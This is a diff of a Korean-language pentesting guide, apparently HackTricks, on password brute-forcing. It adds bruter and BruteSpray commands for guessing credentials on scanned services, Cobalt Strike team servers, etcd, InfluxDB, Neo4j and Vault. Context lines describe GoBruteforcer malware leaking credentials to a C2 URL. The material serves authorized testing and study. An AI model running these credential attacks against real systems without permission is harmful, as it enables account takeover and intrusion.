@@ -105,6 +105,19 @@ GoBruteforcer 악성코드의 스캔 워크플로에서 다음과 같은 동작�
 - 공통 브라우저 User-Agent를 재사용해 트래픽을 정상적인 것처럼 위장하면서, `http://<c2>:9090/pst?i=<ip>&c=<svc_code>&u=<user>&p=<pass>&e=<extra>`와 같은 작은 HTTP GET 비콘으로 **발견된 정보를 유출**합니다(서비스 코드 예: `1=PMA`, `2=MySQL`, `3=FTP`, `4=Postgres`).
 - **phpMyAdmin 대입 공격**은 `GET /index.php?lang=en`으로 가능성이 높은 경로 약 80개를 무차별 대입하고, PMA 표식(`pmahomme` 테마/`phpmyadmin.css`/`navigation.php`)을 감지한 뒤 `codemirror.css?v=X.Y.Z`를 분석해 인증 방식을 구분할 수 있습니다: 버전 `<4.9`에서는 GET 매개변수 `pma_username`/`pma_password`를 허용하고, 버전 `>=4.9`에서는 `server=1`, CSRF `token` 및 동일한 자격 증명을 POST로 전송합니다.
 
+## <span class="translation-source-anchor" id="brute-force-from-scan-files"></span>스캔 파일에서 무차별 대입
+
+포트 스캔에서 찾은 모든 서비스를 테스트할 때 서비스마다 도구를 하나씩 실행하는 대신, [BruteSpray](https://github.com/x90skysn3k/brutespray)와 [bruter](https://github.com/vflame6/bruter)는 Nmap(GNMAP/XML), Nessus, 및 Nexpose 출력을 읽고 검색된 각 서비스에 맞는 모듈을 선택합니다.<sup>[[18]](#references)[[19]](#references)</sup>
+
+```bash
+nmap -sV -oA scan 10.0.0.0/24 # writes scan.nmap, scan.gnmap and scan.xml
+
+brutespray -f scan.gnmap -u admin -p passwords.txt
+
+# Unauthenticated-access checks and vendor default credentials, then the built-in default wordlists
+bruter all -n scan.xml --defaults --vulns
+```
+
 ## <span class="translation-source-anchor" id="services"></span>서비스
 
 서비스 이름을 기준으로 알파벳순 정렬.
@@ -146,7 +159,15 @@ legba scylla --username cassandra --password wordlists/passwords.txt --target lo
 [bruter](https://github.com/vflame6/bruter)
 
 ```bash
-bruter clickhouse -u default -p passwords.txt localhost:9000
+bruter clickhouse -t localhost:9000 -u default -p passwords.txt
+```
+
+### <span class="translation-source-anchor" id="cobalt-strike-team-server"></span>Cobalt Strike 팀 서버
+
+운영자는 하나의 공유 비밀번호로 팀 서버에 연결하므로 추측할 사용자 이름은 없습니다. 시도되는 것은 비밀번호뿐입니다.<sup>[[19]](#references)[[20]](#references)</sup>
+
+```bash
+bruter cobaltstrike -t <IP>:50050 -p passwords.txt
 ```
 
 ### CouchDB
@@ -166,6 +187,12 @@ hydra -L /usr/share/brutex/wordlists/simple-users.txt  -P /usr/share/brutex/word
 
 ```
 hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst localhost -s 9200 http-get /
+```
+
+### etcd
+
+```bash
+bruter etcd -t <IP>:2379 -u root -p passwords.txt
 ```
 
 ### FTP
@@ -220,6 +247,15 @@ hydra -l USERNAME -P /path/to/passwords.txt -f <IP> imap -V
 hydra -S -v -l USERNAME -P /path/to/passwords.txt -s 993 -f <IP> imap -V
 nmap -sV --script imap-brute -p <PORT> <IP>
 legba imap --username user --password data/passwords.txt --target localhost:993
+```
+
+### InfluxDB
+
+인증되지 않은 액세스 및 토큰 기반 2.x API에 대해서는 [InfluxDB 침투 테스트(8086/TCP)](../network-services-pentesting/8086-pentesting-influxdb.md)를 참조하세요.
+
+```bash
+# InfluxDB 1.x HTTP API (Basic authentication)
+bruter influxdb -t <IP>:8086 -u admin -p passwords.txt
 ```
 
 ### IRC
@@ -317,6 +353,14 @@ medusa -h <IP/Host> -u <username> -P <password_list> <-f | to stop medusa on fir
 
 #Legba
 legba mysql --username root --password wordlists/passwords.txt --target localhost:3306
+```
+
+### Neo4j
+
+기본적으로 Neo4j는 로그인에 3회 실패하면 계정을 5초 동안 잠그며, 잠긴 계정은 올바른 비밀번호를 입력해도 로그인이 거부되므로, 속도 제한 없이 비밀번호를 추측하면 유효한 비밀번호를 놓칠 수 있습니다.<sup>[[21]](#references)</sup>
+
+```bash
+bruter neo4j -t <IP>:7687 -u neo4j -p passwords.txt
 ```
 
 ### OracleSQL
@@ -474,7 +518,7 @@ legba smb --target share.company.com --username admin --password data/passwords.
 ### SMPP
 
 ```bash
-bruter smpp -u smppclient1 -p passwords.txt localhost:2775
+bruter smpp -t localhost:2775 -u smppclient1 -p passwords.txt
 ```
 
 ### SMTP
@@ -544,6 +588,15 @@ legba telnet \
     --telnet-pass-prompt "Password: " \
     --telnet-prompt ":~$ " \
     --single-match # this option will stop the program when the first valid pair of credentials will be found, can be used with any plugin
+```
+
+### Vault (HashiCorp)
+
+Vault의 사용자 잠금은 기본적으로 `userpass`, `ldap` 및 `approle` 인증 방법에 사용 설정되어 있습니다. 로그온에 5회 실패하면 사용자가 15분 동안 잠기며, 잠금이 해제될 때까지 로그인할 수 없습니다.<sup>[[22]](#references)</sup>
+
+```bash
+# userpass auth method at its default mount
+bruter vault -t <IP>:8200 -u users.txt -p passwords.txt
 ```
 
 ### VNC
@@ -777,7 +830,7 @@ hash-identifier
 
 - **Rockyou**
 - [**Probable-Wordlists**](https://github.com/berzerk0/Probable-Wordlists)
-- [**Kaonashi**](https://github.com/kaonashi-passwords/Kaonashi/tree/master/wordlists)
+- [**가오나시**](https://github.com/kaonashi-passwords/Kaonashi/tree/master/wordlists)
 - [**Seclists - 암호**](https://github.com/danielmiessler/SecLists/tree/master/Passwords)
 
 ### <span class="translation-source-anchor" id="wordlist-generation-tools"></span>**단어 목록 생성 도구**
@@ -1040,4 +1093,9 @@ Windows 해시 크래킹
 - [15] [hate_crack LLM 대상 정책](https://github.com/trustedsec/hate_crack/blob/main/hate_crack/llm.py)
 - [16] [bkcrack 사용법](https://github.com/kimci86/bkcrack/blob/master/readme.md)
 - [17] [bkcrack 알려진 평문 튜토리얼](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
+- [18] [BruteSpray 저장소 및 사용법](https://github.com/x90skysn3k/brutespray)
+- [19] [bruter 저장소 및 사용법](https://github.com/vflame6/bruter)
+- [20] [Cobalt Strike 사용자 가이드: 팀 서버 시작하기](https://hstechdocs.helpsystems.com/manuals/cobaltstrike/current/userguide/content/topics/welcome_starting-cs-team-server.htm)
+- [21] [Neo4j 구성 설정: `dbms.security.auth_max_failed_attempts` 및 `dbms.security.auth_lock_time`](https://neo4j.com/docs/operations-manual/current/configuration/configuration-settings/#config_dbms.security.auth_max_failed_attempts)
+- [22] [Vault 사용자 잠금](https://developer.hashicorp.com/vault/docs/concepts/user-lockout)
 {{#include ../banners/hacktricks-training.md}}
